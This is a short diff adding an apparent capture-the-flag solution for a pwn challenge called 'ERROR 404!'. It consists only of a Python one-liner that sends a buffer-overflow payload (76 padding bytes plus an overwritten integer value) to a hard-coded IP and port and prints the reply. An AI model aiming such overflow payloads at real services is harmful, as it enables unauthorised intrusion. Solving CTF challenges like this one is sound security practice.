@@ -1,0 +1,11 @@
+pwn/ERROR 404! — one-shot
+
+Bash
+
+python3 -c "
+import socket
+p=b'A'*76 + b'\x39\x05\x00\x00' + b'\n'
+s=socket.create_connection(('34.100.195.217',5001))
+s.sendall(p)
+print(s.recv(4096).decode(errors='replace'))
+"
